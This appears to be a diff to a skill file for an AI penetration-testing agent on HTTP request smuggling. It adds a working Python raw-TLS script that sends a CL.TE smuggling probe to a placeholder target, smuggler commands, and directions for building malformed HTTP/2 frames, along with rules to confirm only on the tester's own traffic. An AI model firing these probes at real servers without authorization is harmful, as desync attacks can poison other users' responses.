@@ -1,3 +1,8 @@
+---
+name: http2_desync
+description: HTTP/2 desync and request smuggling — H2.CL and H2.TE downgrades, header injection through HTTP/2, client-side and pause-based desync, safe detection and proof
+---
+
 # HTTP Request Smuggling & Desync
 
 > Smuggling is a parser differential: front-end and back-end disagree about where
@@ -137,11 +142,40 @@ other site users on the same connection.
 ## Tooling
 
 ```bash
-# smuggler.py — CL.TE / TE.CL / TE.TE detection across paths
-python3 smuggler.py -u https://target
-# h2c smuggling
-python3 h2csmuggler.py -x https://target http://127.0.0.1:8080
+# smuggler (preinstalled, /opt/smuggler) — CL.TE / TE.CL timing detection with many TE mutations
+smuggler -u https://target/ -t 10
 ```
+
+`curl` and `requests` normalise framing, so send ambiguous HTTP/1.1 requests
+over a raw TLS socket:
+
+```python
+import socket, ssl, time
+def raw(host, data: bytes, port=443, timeout=12):
+    s = ssl.create_default_context().wrap_socket(socket.create_connection((host, port), timeout=timeout), server_hostname=host)
+    t = time.time(); s.sendall(data); out = b""
+    try:
+        while chunk := s.recv(65536): out += chunk
+    except socket.timeout: pass
+    return round(time.time() - t, 1), out[:300]
+req = (b"POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\n"
+       b"Transfer-Encoding: chunked\r\nConnection: close\r\n\r\n1\r\nZ\r\nQ")
+print(raw("target.com", req))     # ~timeout vs a fast control without TE = CL.TE candidate
+```
+
+HTTP/2 downgrade probes (H2.CL, H2.TE, CRLF in header values) need frames
+that HTTP/2 clients refuse to build: use the `h2` library (in the venv,
+`/app/.venv/bin/python`) with `h2.config.H2Configuration(validate_outbound_headers=False, normalize_outbound_headers=False)`
+so it sends `content-length` that disagrees with the DATA frame, or
+`transfer-encoding: chunked`. There is no h2c smuggler in the sandbox; test
+h2c by sending `Upgrade: h2c` + `HTTP2-Settings` through the proxy and checking
+for `101 Switching Protocols`.
+
+**Confirm on your own traffic only.** For the differential, send the attack and
+your own follow-up on the same connection (or back-to-back within a second),
+and use a smuggled prefix that only changes *your* next response (`GET /404-baz-<token>`).
+Never use the request-capture pattern against real users: if capture is the
+impact, describe it, or capture your own second account's request.
 
 ## Proof standard
 
